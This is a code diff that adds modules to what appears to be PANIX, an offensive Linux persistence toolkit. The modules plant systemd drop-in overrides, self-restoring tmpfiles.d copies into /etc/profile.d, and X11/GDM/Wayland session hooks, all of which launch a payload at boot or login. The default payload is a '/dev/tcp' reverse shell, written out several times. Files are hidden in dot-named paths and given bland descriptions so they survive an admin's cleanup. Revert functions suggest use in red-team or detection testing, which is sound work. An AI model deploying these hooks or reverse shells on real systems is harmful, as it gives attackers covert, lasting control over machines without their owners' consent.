+				"polkit"
+				"ssh"
+				"sshd"
+			)
+
+			for candidate in "${candidates[@]}"; do
+				# Must be enabled (starts at boot)
+				if ! systemctl is-enabled "${candidate}.service" &>/dev/null; then
+					continue
+				fi
+				# Skip socket-activated services — the .service unit
+				# won't start on its own at boot
+				if is_socket_activated "$candidate"; then
+					echo "[*] Skipping ${candidate}.service (socket-activated, won't start at boot)."
+					continue
+				fi
+				# Verify it's actually running
+				if systemctl is-active "${candidate}.service" &>/dev/null; then
+					target_service="$candidate"
+					break
+				fi
+			done
+		else
+			# User services — pick from common user session services.
+			# These start when the user session begins (graphical login).
+			local candidates=(
+				"pipewire"
+				"pulseaudio"
+				"dbus"
+				"gpg-agent"
+				"at-spi-dbus-bus"
+			)
+
+			for candidate in "${candidates[@]}"; do
+				if systemctl --user is-active "${candidate}.service" &>/dev/null; then
+					target_service="$candidate"
+					break
+				fi
+			done
+		fi
+
+		if [[ -z "$target_service" ]]; then
+			echo "[-] Error: Could not auto-detect a suitable running service."
+			echo "    Specify a target with --service <name>."
+			exit 1
+		fi
+
+		echo "[*] Auto-detected target service: ${target_service}.service"
+	else
+		# Validate user-specified service exists
+		if check_root; then
+			if ! systemctl cat "${target_service}.service" &>/dev/null; then
+				echo "[-] Warning: '${target_service}.service' does not appear to be a known system service."
+				echo "    Proceeding anyway — the drop-in will take effect if the service is installed later."
+			fi
+			# Warn about socket-activated services
+			if is_socket_activated "$target_service"; then
+				echo "[!] Warning: '${target_service}.service' appears to be socket-activated."
+				echo "[!] The drop-in may NOT fire on boot (only on manual restart)."
+				echo "[!] Consider using a non-socket-activated service like 'cron' instead."
+			fi
+		else
+			if ! systemctl --user cat "${target_service}.service" &>/dev/null; then
+				echo "[-] Warning: '${target_service}.service' does not appear to be a known user service."
+				echo "    Proceeding anyway — the drop-in will take effect if the service is installed later."
+			fi
+		fi
+		echo "[*] Target service: ${target_service}.service"
+	fi
+
+	# ================================================================
+	# Deploy the drop-in override
+	# ================================================================
+	# We use a wrapper script instead of inlining the payload in
+	# ExecStartPost=. This avoids:
+	#   1. Nested quoting issues (systemd's exec parser breaks on
+	#      single quotes inside single-quoted /bin/sh -c '...' args)
+	#   2. Boot timing — the wrapper includes a small delay so the
+	#      network is up before the reverse shell connects.
+	#
+	# The drop-in override .conf points ExecStartPost= at the wrapper.
+
+	local dropin_dir=""
+	local dropin_conf=""
+	local wrapper_script=""
+
+	if check_root; then
+		dropin_dir="/etc/systemd/system/${target_service}.service.d"
+		dropin_conf="${dropin_dir}/override.conf"
+		wrapper_script="/usr/local/lib/.panix-dropin.sh"
+	else
+		dropin_dir="${HOME}/.config/systemd/user/${target_service}.service.d"
+		dropin_conf="${dropin_dir}/override.conf"
+		wrapper_script="${HOME}/.local/lib/.panix-dropin.sh"
+	fi
+
+	mkdir -p "$dropin_dir"
+	mkdir -p "$(dirname "$wrapper_script")"
+
+	# Create the wrapper script.
+	# The sleep gives the network stack time to initialise on boot.
+	printf '#!/bin/sh\n# PANIX\nsleep 10\n%s\n' "$payload" > "$wrapper_script"
+	chmod 0755 "$wrapper_script"
+	echo "[+] Created wrapper script: $wrapper_script"
+
+	# Write the drop-in override
+	printf '# PANIX\n[Service]\nExecStartPost=%s\n' "$wrapper_script" > "$dropin_conf"
+
+	if [[ ! -f "$dropin_conf" ]]; then
+		echo "[-] Error: Failed to create drop-in override at $dropin_conf."
+		exit 1
+	fi
+
+	chmod 0644 "$dropin_conf"
+	echo "[+] Created drop-in override: $dropin_conf"
+
+	# Fix ownership when running as root for non-root users' user services
+	if check_root && [[ "$dropin_dir" == /home/* ]]; then
+		local home_dir
+		home_dir=$(echo "$dropin_dir" | grep -oP '^/home/[^/]+')
+		local owner
+		owner=$(stat -c '%U:%G' "$home_dir" 2>/dev/null)
+		if [[ -n "$owner" ]]; then
+			chown -R "$owner" "${home_dir}/.config/systemd"
+			chown "$owner" "$wrapper_script"
+			chown "$owner" "$(dirname "$wrapper_script")"
+		fi
+	fi
+
+	# Reload the daemon so systemd picks up the new drop-in
+	if check_root; then
+		systemctl daemon-reload
+		echo "[+] Reloaded systemd daemon."
+	else
+		systemctl --user daemon-reload
+		echo "[+] Reloaded user systemd daemon."
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] Systemd drop-in persistence established!"
+	echo "[*] Drop-in:  $dropin_conf"
+	echo "[*] Wrapper:  $wrapper_script"
+	echo "[*] Payload fires via ExecStartPost= every time ${target_service}.service starts."
+	if check_root; then
+		echo "[*] To trigger immediately: sudo systemctl restart ${target_service}.service"
+	else
+		echo "[*] To trigger immediately: systemctl --user restart ${target_service}.service"
+	fi
+	echo "[*] Persistence survives reboots — the drop-in loads automatically."
+}
+
+# Revert Module: revert_systemd_dropin.sh
+revert_systemd_dropin() {
+	usage_revert_systemd_dropin() {
+		echo "Usage: ./panix.sh --revert systemd-dropin"
+		echo "Reverts any changes made by the setup_systemd_dropin module."
+	}
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Remove PANIX drop-in overrides from system services
+	# ================================================================
+	# System drop-ins live in /etc/systemd/system/<service>.service.d/
+	# We look for .conf files containing "# PANIX".
+
+	if check_root; then
+		local system_dropin_base="/etc/systemd/system"
+		local system_daemon_reload=0
+
+		for dropin_dir in "${system_dropin_base}"/*.service.d; do
+			if [[ -d "$dropin_dir" ]]; then
+				for conf_file in "${dropin_dir}"/*.conf; do
+					if [[ -f "$conf_file" ]] && grep -q "# PANIX" "$conf_file" 2>/dev/null; then
+						rm -f "$conf_file"
+						echo "[+] Removed drop-in override: $conf_file"
+						found=1
+						system_daemon_reload=1
+
+						# Remove the .service.d directory if now empty
+						if [[ -z "$(ls -A "$dropin_dir" 2>/dev/null)" ]]; then
+							rmdir "$dropin_dir" 2>/dev/null
+							echo "[+] Removed empty drop-in directory: $dropin_dir"
+						fi
+					fi
+				done
+			fi
+		done
+
+		# Remove system-level wrapper script
+		local system_wrapper="/usr/local/lib/.panix-dropin.sh"
+		if [[ -f "$system_wrapper" ]] && grep -q "# PANIX" "$system_wrapper" 2>/dev/null; then
+			rm -f "$system_wrapper"
+			echo "[+] Removed wrapper script: $system_wrapper"
+			found=1
+		fi
+
+		if [[ $system_daemon_reload -eq 1 ]]; then
+			systemctl daemon-reload
+			echo "[+] Reloaded systemd daemon."
+		fi
+	fi
+
+	# ================================================================
+	# Step 2: Remove PANIX drop-in overrides from user services
+	# ================================================================
+	# User drop-ins live in ~/.config/systemd/user/<service>.service.d/
+
+	revert_user_dropins() {
+		local home_dir="$1"
+		local user_dropin_base="${home_dir}/.config/systemd/user"
+		local user_daemon_reload=0
+
+		if [[ ! -d "$user_dropin_base" ]]; then
+			# Still check for orphaned wrapper script
+			local user_wrapper="${home_dir}/.local/lib/.panix-dropin.sh"
+			if [[ -f "$user_wrapper" ]] && grep -q "# PANIX" "$user_wrapper" 2>/dev/null; then
+				rm -f "$user_wrapper"
+				echo "[+] Removed wrapper script: $user_wrapper"
+				found=1
+			fi
+			return
+		fi
+
+		for dropin_dir in "${user_dropin_base}"/*.service.d; do
+			if [[ -d "$dropin_dir" ]]; then
+				for conf_file in "${dropin_dir}"/*.conf; do
+					if [[ -f "$conf_file" ]] && grep -q "# PANIX" "$conf_file" 2>/dev/null; then
+						rm -f "$conf_file"
+						echo "[+] Removed drop-in override: $conf_file"
+						found=1
+						user_daemon_reload=1
+
+						# Remove the .service.d directory if now empty
+						if [[ -z "$(ls -A "$dropin_dir" 2>/dev/null)" ]]; then
+							rmdir "$dropin_dir" 2>/dev/null
+							echo "[+] Removed empty drop-in directory: $dropin_dir"
+						fi
+					fi
+				done
+			fi
+		done
+
+		# Remove user-level wrapper script
+		local user_wrapper="${home_dir}/.local/lib/.panix-dropin.sh"
+		if [[ -f "$user_wrapper" ]] && grep -q "# PANIX" "$user_wrapper" 2>/dev/null; then
+			rm -f "$user_wrapper"
+			echo "[+] Removed wrapper script: $user_wrapper"
+			found=1
+		fi
+
+		if [[ $user_daemon_reload -eq 1 ]]; then
+			# Try to reload the user daemon
+			local username
+			username=$(basename "$home_dir")
+			if check_root; then
+				# When running as root, use su to reload the user daemon
+				su - "$username" -c "systemctl --user daemon-reload" 2>/dev/null
+			else
+				systemctl --user daemon-reload 2>/dev/null
+			fi
+			echo "[+] Reloaded user systemd daemon for: $home_dir"
+		fi
+	}
+
+	if check_root; then
+		for user_home in /home/*; do
+			if [[ -d "$user_home" ]]; then
+				revert_user_dropins "$user_home"
+			fi
+		done
+		revert_user_dropins "/root"
+	else
+		revert_user_dropins "$HOME"
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX systemd drop-in persistence artifacts found."
+	else
+		echo "[+] Systemd drop-in persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_tmpfiles.sh
+setup_tmpfiles() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# Reference: systemd-tmpfiles(8), tmpfiles.d(5)
+	#
+	# systemd-tmpfiles manages temporary and volatile files/directories.
+	# It reads configuration from /etc/tmpfiles.d/, /usr/lib/tmpfiles.d/,
+	# and /run/tmpfiles.d/ at boot (via systemd-tmpfiles-setup.service).
+	#
+	# This module abuses tmpfiles.d as a PERSISTENCE ENABLER:
+	# 1. Stores a payload in a hidden location (/usr/local/lib/.panix/)
+	# 2. Creates a tmpfiles.d config that uses the C (copy) type to
+	#    recreate the payload at /etc/profile.d/ on every boot
+	# 3. If an admin deletes the profile.d script, systemd-tmpfiles
+	#    automatically recreates it on next boot from the hidden source
+	#
+	# This is NOT a standalone persistence technique — execution depends
+	# on shell profile sourcing at user login. The tmpfiles.d config acts
+	# as a self-healing mechanism for the persistence artifact.
+	#
+	# tmpfiles.d type reference:
+	#   C  = Copy file (only if destination doesn't exist)
+	#   f  = Create file with inline content (only if doesn't exist)
+	#   f+ = Create or overwrite file with inline content
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		exit 1
+	fi
+
+	usage_tmpfiles() {
+		echo "Usage: ./panix.sh --tmpfiles [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --tmpfiles --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --tmpfiles --custom --payload 'nohup setsid bash -c \"bash -i >& /dev/tcp/10.10.10.10/1337 0>&1\" > /dev/null 2>&1 &'"
+				exit 0
+				;;
+			--help|-h )
+				usage_tmpfiles
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --tmpfiles: $1"
+				echo "Try './panix.sh --tmpfiles --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# Validate arguments
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --tmpfiles --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --tmpfiles --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --tmpfiles --help' for more information."
+			exit 1
+		fi
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+	fi
+
+	if [[ $custom -eq 1 ]]; then
+		if [[ -z $payload ]]; then
+			echo "Error: --payload must be specified when using --custom."
+			echo "Try './panix.sh --tmpfiles --help' for more information."
+			exit 1
+		fi
+	fi
+
+	# ================================================================
+	# Step 1: Verify systemd-tmpfiles is available
+	# ================================================================
+
+	if ! command -v systemd-tmpfiles &>/dev/null; then
+		echo "Error: systemd-tmpfiles is not available on this system."
+		echo "This module requires a systemd-based distribution."
+		exit 1
+	fi
+
+	echo "[+] systemd-tmpfiles is available."
+
+	# ================================================================
+	# Step 2: Create the hidden payload source file
+	# ================================================================
+	# This is the "source of truth" that tmpfiles.d copies from.
+	# Stored in a non-obvious location to avoid casual discovery.
+
+	local payload_dir="/usr/local/lib/.panix"
+	local payload_file="${payload_dir}/.payload"
+	local profile_target="/etc/profile.d/panix.sh"
+	local tmpfiles_conf="/etc/tmpfiles.d/panix.conf"
+
+	# Verify /etc/tmpfiles.d/ exists
+	if [[ ! -d /etc/tmpfiles.d ]]; then
+		echo "Error: /etc/tmpfiles.d/ does not exist on this system."
+		exit 1
+	fi
+
+	# Verify /etc/profile.d/ exists
+	if [[ ! -d /etc/profile.d ]]; then
+		echo "Error: /etc/profile.d/ does not exist on this system."
+		exit 1
+	fi
+
+	mkdir -p "$payload_dir"
+
+	printf '#!/bin/bash\n# PANIX\n%s\n' "$payload" > "$payload_file"
+	chmod 0644 "$payload_file"
+	echo "[+] Created hidden payload source: $payload_file"
+
+	# ================================================================
+	# Step 3: Create tmpfiles.d configuration
+	# ================================================================
+	# Uses the C (copy) type: copies source to destination ONLY if the
+	# destination does not exist. This means:
+	# - On first boot: file is created from source
+	# - Admin deletes it: next boot recreates it
+	# - Admin modifies it: tmpfiles leaves it alone (file exists)
+	#
+	# Format: Type Path Mode User Group Age Argument
+
+	printf '# PANIX tmpfiles.d persistence enabler\nC %s 0644 root root - %s\n' \
+		"$profile_target" "$payload_file" > "$tmpfiles_conf"
+
+	chmod 0644 "$tmpfiles_conf"
+	echo "[+] Created tmpfiles.d config: $tmpfiles_conf"
+
+	# ================================================================
+	# Step 4: Apply immediately with systemd-tmpfiles --create
+	# ================================================================
+
+	systemd-tmpfiles --create "$tmpfiles_conf" 2>/dev/null
+	if [[ $? -eq 0 && -f "$profile_target" ]]; then
+		echo "[+] Applied tmpfiles config — profile.d script created."
+	else
+		# Fallback: copy manually if systemd-tmpfiles fails
+		cp "$payload_file" "$profile_target"
+		chmod 0644 "$profile_target"
+		chown root:root "$profile_target"
+		echo "[+] Manually copied payload to: $profile_target"
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] Tmpfiles.d persistence enabler established!"
+	echo "[*] Hidden payload source: $payload_file"
+	echo "[*] Tmpfiles.d config:     $tmpfiles_conf"
+	echo "[*] Profile.d target:      $profile_target"
+	echo ""
+	echo "[*] Self-healing: if $profile_target is deleted,"
+	echo "    systemd-tmpfiles recreates it from $payload_file on next boot."
+	echo "[*] Payload executes when any user logs in (shell profile sourcing)."
+	echo ""
+	echo "[*] NOTE: This is a persistence ENABLER — the tmpfiles.d config"
+	echo "    ensures the profile.d script survives deletion. Execution"
+	echo "    depends on shell profile sourcing at login."
+}
+
+# Revert Module: revert_tmpfiles.sh
+revert_tmpfiles() {
+	usage_revert_tmpfiles() {
+		echo "Usage: ./panix.sh --revert tmpfiles"
+		echo "Reverts any changes made by the setup_tmpfiles module."
+	}
+
+	# Ensure the function is run as root
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Remove tmpfiles.d configuration files
+	# ================================================================
+
+	local tmpfiles_conf_dirs=(
+		"/etc/tmpfiles.d"
+		"/usr/lib/tmpfiles.d"
+		"/run/tmpfiles.d"
+	)
+
+	for conf_dir in "${tmpfiles_conf_dirs[@]}"; do
+		if [[ -d "$conf_dir" ]]; then
+			for conf_file in "${conf_dir}"/*.conf; do
+				if [[ -f "$conf_file" ]] && grep -q "# PANIX" "$conf_file" 2>/dev/null; then
+					rm -f "$conf_file"
+					echo "[+] Removed tmpfiles.d config: $conf_file"
+					found=1
+				fi
+			done
+		fi
+	done
+
+	# ================================================================
+	# Step 2: Remove the profile.d payload script
+	# ================================================================
+
+	if [[ -f /etc/profile.d/panix.sh ]] && grep -q "# PANIX" /etc/profile.d/panix.sh 2>/dev/null; then
+		rm -f /etc/profile.d/panix.sh
+		echo "[+] Removed profile.d script: /etc/profile.d/panix.sh"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 3: Remove the hidden payload source
+	# ================================================================
+
+	local payload_dir="/usr/local/lib/.panix"
+
+	if [[ -d "$payload_dir" ]]; then
+		# Remove PANIX-marked files in the directory
+		for payload_file in "${payload_dir}"/*; do
+			if [[ -f "$payload_file" ]] && grep -q "# PANIX" "$payload_file" 2>/dev/null; then
+				rm -f "$payload_file"
+				echo "[+] Removed hidden payload: $payload_file"
+				found=1
+			fi
+		done
+		# Also check hidden files (dotfiles)
+		for payload_file in "${payload_dir}"/.*; do
+			if [[ -f "$payload_file" ]] && grep -q "# PANIX" "$payload_file" 2>/dev/null; then
+				rm -f "$payload_file"
+				echo "[+] Removed hidden payload: $payload_file"
+				found=1
+			fi
+		done
+		# Remove the directory if empty
+		if [[ -z "$(ls -A "$payload_dir" 2>/dev/null)" ]]; then
+			rmdir "$payload_dir" 2>/dev/null
+			echo "[+] Removed empty directory: $payload_dir"
+		fi
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX tmpfiles.d persistence artifacts found."
+	else
+		echo "[+] Tmpfiles.d persistence reverted."
+	fi
+
+	return 0
 }
 
 # Module: setup_udev.sh
@@ -9019,6 +13991,708 @@ revert_xdg() {
 	return 0
 }
 
+# Module: setup_xsession.sh
+setup_graphical_session() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# X11 / display manager session hook persistence.
+	#
+	# Abuses graphical session startup hooks to execute a payload when
+	# a user logs in via the display manager (GDM, LightDM, SDDM, startx).
+	#
+	# System-wide hooks (root required):
+	#   /etc/X11/Xsession.d/*   — Sourced by Xsession on Debian/Ubuntu/derivatives
+	#   GDM PostLogin/Default    — Executed by GDM after authentication
+	#   LightDM session-setup    — Executed by LightDM before the user session
+	#   SDDM Xsetup             — Executed before the X server session
+	#
+	# User-level hooks (auto-detected, no root required):
+	#   ~/.xsessionrc            — Sourced by Xsession on Debian/Ubuntu (X11 sessions)
+	#   ~/.xprofile              — Sourced by SDDM, some GDM/LightDM setups
+	#
+	# The module auto-detects which display managers AND which user-level
+	# hooks are present. It only deploys user-level hooks that are confirmed
+	# to be sourced by the system's session startup scripts. If no user-level
+	# hooks are detected, the non-root path will error with suggestions.
+
+	usage_graphical_session() {
+		echo "Usage: ./panix.sh --graphical-session [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default (as root — deploys to all detected display manager hooks):"
+				echo "sudo ./panix.sh --graphical-session --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--default (as user — deploys to detected user-level hooks):"
+				echo "./panix.sh --graphical-session --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --graphical-session --custom --payload 'nohup setsid bash -c \"bash -i >& /dev/tcp/10.10.10.10/1337 0>&1\" > /dev/null 2>&1 &'"
+				exit 0
+				;;
+			--help|-h )
+				usage_graphical_session
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --graphical-session: $1"
+				echo "Try './panix.sh --graphical-session --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# Validate arguments
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --graphical-session --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --graphical-session --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --graphical-session --help' for more information."
+			exit 1
+		fi
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+	fi
+
+	if [[ $custom -eq 1 ]]; then
+		if [[ -z $payload ]]; then
+			echo "Error: --payload must be specified when using --custom."
+			echo "Try './panix.sh --graphical-session --help' for more information."
+			exit 1
+		fi
+	fi
+
+	local deployed=0
+
+	# ================================================================
+	# Detect session type: X11 vs Wayland
+	# ================================================================
+	# ~/.xsessionrc and ~/.xprofile are ONLY sourced during X11 sessions
+	# (via the /etc/X11/Xsession chain). On Wayland sessions (the default
+	# on modern Ubuntu/Fedora with GDM), these files are never read.
+	# The root-only hooks (GDM PostLogin, Xsession.d) work on both.
+
+	local wayland_default=0
+
+	# Method 1: Check XDG_SESSION_TYPE (set in graphical sessions)
+	if [[ "$XDG_SESSION_TYPE" == "wayland" ]]; then
+		wayland_default=1
+	elif [[ "$XDG_SESSION_TYPE" == "x11" ]]; then
+		wayland_default=0
+	fi
+
+	# Method 2: Use loginctl to check active graphical sessions
+	# More reliable than XDG_SESSION_TYPE when running from SSH/tty
+	if [[ -z "$XDG_SESSION_TYPE" || "$XDG_SESSION_TYPE" == "tty" ]]; then
+		if command -v loginctl &>/dev/null; then
+			local graphical_session_id
+			graphical_session_id=$(loginctl list-sessions --no-legend 2>/dev/null | awk '{print $1}' | while read -r sid; do
+				local stype
+				stype=$(loginctl show-session "$sid" -p Type --value 2>/dev/null)
+				if [[ "$stype" == "wayland" || "$stype" == "x11" ]]; then
+					echo "$sid"
+					break
+				fi
+			done)
+
+			if [[ -n "$graphical_session_id" ]]; then
+				local session_type
+				session_type=$(loginctl show-session "$graphical_session_id" -p Type --value 2>/dev/null)
+				if [[ "$session_type" == "wayland" ]]; then
+					wayland_default=1
+				elif [[ "$session_type" == "x11" ]]; then
+					wayland_default=0
+				fi
+			fi
+		fi
+	fi
+
+	# Method 3: Fall back to GDM config if no active session found
+	if [[ $wayland_default -eq 0 && ( -z "$XDG_SESSION_TYPE" || "$XDG_SESSION_TYPE" == "tty" ) ]]; then
+		for gdm_conf in /etc/gdm3/custom.conf /etc/gdm/custom.conf; do
+			if [[ -f "$gdm_conf" ]]; then
+				if grep -q "^WaylandEnable=false" "$gdm_conf" 2>/dev/null; then
+					wayland_default=0
+				else
+					wayland_default=1
+				fi
+				break
+			fi
+		done
+	fi
+
+	# ================================================================
+	# Detect which user-level session hooks exist in the X11 chain
+	# ================================================================
+	# These are X11-only hooks — they exist on the system but only fire
+	# when the user logs in to an X11 session.
+
+	local user_hook_targets=()
+
+	# Check for ~/.xsessionrc sourcing in Xsession.d
+	# Debian/Ubuntu: /etc/X11/Xsession.d/40x11-common_xsessionrc
+	if grep -rql 'xsessionrc' /etc/X11/Xsession.d/ 2>/dev/null; then
+		user_hook_targets+=(".xsessionrc")
+	fi
+
+	# Check for ~/.xprofile sourcing in display manager session scripts
+	local xprofile_found=0
+	for session_script in \
+		/etc/X11/Xsession \
+		/etc/gdm3/Xsession \
+		/etc/gdm/Xsession \
+		/etc/lightdm/Xsession \
+		/usr/share/sddm/scripts/Xsession \
+		/usr/share/lightdm/lightdm.conf.d/*.conf; do
+		if [[ -f "$session_script" ]] && grep -q 'xprofile' "$session_script" 2>/dev/null; then
+			xprofile_found=1
+			break
+		fi
+	done
+
+	# Also check Xsession.d drop-ins for xprofile references
+	if [[ $xprofile_found -eq 0 ]]; then
+		if grep -rql 'xprofile' /etc/X11/Xsession.d/ 2>/dev/null; then
+			xprofile_found=1
+		fi
+	fi
+
+	if [[ $xprofile_found -eq 1 ]]; then
+		user_hook_targets+=(".xprofile")
+	fi
+
+	if [[ ${#user_hook_targets[@]} -gt 0 ]]; then
+		echo "[*] Detected user-level X11 session hooks: ${user_hook_targets[*]}"
+	else
+		echo "[*] No user-level session hooks (~/.xprofile, ~/.xsessionrc) found in X11 chain."
+	fi
+
+	if [[ $wayland_default -eq 1 ]]; then
+		echo "[!] Wayland session detected — user-level hooks (.xsessionrc/.xprofile) only fire on X11 sessions."
+	fi
+
+	# ================================================================
+	# Helper: deploy payload to a single user-level session hook file
+	# ================================================================
+
+	deploy_user_hook() {
+		local home_dir="$1"
+		local hook_file="$2"
+		local target="${home_dir}/${hook_file}"
+
+		# Skip if already injected
+		if [[ -f "$target" ]] && grep -q "# PANIX" "$target" 2>/dev/null; then
+			echo "[*] Already injected, skipping: $target"
+			return
+		fi
+
+		# Backup existing file if present
+		if [[ -f "$target" ]] && ! grep -q "# PANIX" "$target" 2>/dev/null; then
+			cp "$target" "${target}.bak"
+			echo "[*] Backed up existing ${hook_file} to ${target}.bak"
+		fi
+
+		# Append payload (backgrounded so the session continues normally)
+		printf '\n# PANIX\n%s\n' "$payload" >> "$target"
+		echo "[+] Deployed payload to: $target"
+
+		# Fix ownership when running as root for non-root users
+		if check_root && [[ "$home_dir" != "/root" ]]; then
+			local owner
+			owner=$(stat -c '%U:%G' "$home_dir" 2>/dev/null)
+			if [[ -n "$owner" ]]; then
+				chown "$owner" "$target"
+				if [[ -f "${target}.bak" ]]; then
+					chown "$owner" "${target}.bak"
+				fi
+			fi
+		fi
+
+		deployed=1
+	}
+
+	# Helper: deploy all detected X11 hooks for a single user
+	deploy_user_hooks() {
+		local home_dir="$1"
+		for hook in "${user_hook_targets[@]}"; do
+			deploy_user_hook "$home_dir" "$hook"
+		done
+	}
+
+	# ================================================================
+	# Helper: deploy Wayland-compatible systemd user unit
+	# ================================================================
+	# On Wayland, ~/.xprofile and ~/.xsessionrc are never sourced.
+	# Instead we create a systemd user service that is pulled in by
+	# graphical-session.target — activated by GNOME, KDE, etc. when
+	# the graphical session starts (works on both X11 and Wayland).
+	#
+	# We manually create the WantedBy symlink instead of running
+	# "systemctl --user enable" so this works when deploying as root
+	# for other users.
+
+	deploy_wayland_user_unit() {
+		local home_dir="$1"
+		local unit_dir="${home_dir}/.config/systemd/user"
+		local wants_dir="${unit_dir}/graphical-session.target.wants"
+		local script_path="${home_dir}/.local/bin/panix-graphical-session.sh"
+		local unit_file="${unit_dir}/panix-graphical-session.service"
+		local unit_name="panix-graphical-session.service"
+
+		# Skip if already deployed
+		if [[ -f "$unit_file" ]] && grep -q "# PANIX" "$unit_file" 2>/dev/null; then
+			echo "[*] Wayland user unit already deployed, skipping: $unit_file"
+			return
+		fi
+
+		mkdir -p "$unit_dir" "$wants_dir" "$(dirname "$script_path")"
+
+		# Create the payload script
+		printf '#!/bin/bash\n# PANIX\n%s\n' "$payload" > "$script_path"
+		chmod +x "$script_path"
+		echo "[+] Created payload script: $script_path"
+
+		# Create the systemd user service
+		# Type=oneshot: run once on session start
+		# KillMode=none: don't kill the detached reverse shell when the unit exits
+		cat > "$unit_file" <<-UNIT
+		# PANIX
+		[Unit]
+		Description=Session Services
+		After=graphical-session.target
+
+		[Service]
+		Type=oneshot
+		KillMode=none
+		ExecStart=${script_path}
+
+		[Install]
+		WantedBy=graphical-session.target
+		UNIT
+		echo "[+] Created systemd user unit: $unit_file"
+
+		# Create the WantedBy symlink (equivalent to systemctl --user enable)
+		ln -sf "$unit_file" "${wants_dir}/${unit_name}" 2>/dev/null
+		echo "[+] Enabled unit via symlink: ${wants_dir}/${unit_name}"
+
+		# Fix ownership when running as root for non-root users
+		if check_root && [[ "$home_dir" != "/root" ]]; then
+			local owner
+			owner=$(stat -c '%U:%G' "$home_dir" 2>/dev/null)
+			if [[ -n "$owner" ]]; then
+				chown -R "$owner" "${home_dir}/.config/systemd"
+				chown "$owner" "$script_path"
+				chown "$owner" "$(dirname "$script_path")"
+			fi
+		fi
+
+		deployed=1
+	}
+
+	if check_root; then
+		echo "[*] Running as root — deploying to all detected display manager hooks."
+		echo ""
+
+		# ============================================================
+		# Hook 1: /etc/X11/Xsession.d/ drop-in (Debian/Ubuntu/derivatives)
+		# ============================================================
+		# The Xsession script sources all files in /etc/X11/Xsession.d/
+		# in alphabetical order during graphical login. Files are sourced
+		# (with "."), not executed — no shebang needed.
+		# This is used by GDM, LightDM, and SDDM on Debian-based systems.
+
+		if [[ -d /etc/X11/Xsession.d ]]; then
+			local xsession_script="/etc/X11/Xsession.d/99panix"
+			printf '# PANIX — X session persistence hook\n%s\n' "$payload" > "$xsession_script"
+			chmod 0644 "$xsession_script"
+			echo "[+] Created Xsession.d drop-in: $xsession_script"
+			deployed=1
+		fi
+
+		# ============================================================
+		# Hook 2: GDM PostLogin script
+		# ============================================================
+		# GDM runs executable scripts in its PostLogin directory after
+		# successful authentication. The "Default" script runs for all
+		# users. Works with both X11 and Wayland sessions.
+		#   Debian/Ubuntu: /etc/gdm3/PostLogin/
+		#   RHEL/Fedora:   /etc/gdm/PostLogin/
+
+		local gdm_postlogin_dir=""
+		if [[ -d /etc/gdm3/PostLogin ]]; then
